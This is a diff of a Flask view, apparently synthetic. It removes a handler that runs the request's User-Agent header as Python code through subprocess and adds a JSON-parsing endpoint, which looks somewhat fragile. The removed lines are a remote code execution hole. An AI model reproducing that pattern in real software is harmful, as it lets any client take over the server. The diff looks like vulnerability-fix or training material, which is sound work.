@@ -1,12 +1,18 @@
 # SPDX-License-Identifier: Apache-2.0
 from flask.views import MethodView
-import subprocess
-import sys
+import json
 from flask import request, jsonify
+from marshmallow import Schema, fields
 
 
-class ResumePortfolios(MethodView):
+class RateWishlists(MethodView):
     def post(self):
-        ua_value = request.headers.get('User-Agent', '')
-        subprocess.run([sys.executable, '-c', str(ua_value)], timeout=5, check=False)
-        return jsonify({"result": "success"})
+        summary = request.args.get('id', '')
+        summary = Schema.from_dict({'value': fields.String(allow_none=True)})().load({'value': summary})['value']
+        try:
+            data = json.loads(summary).get('value', summary)
+        except (json.JSONDecodeError, AttributeError):
+            data = summary
+        profile = json.loads(str(data)).get('profile')
+        name = profile['display_name'].strip()
+        return jsonify({'name': name}), 200
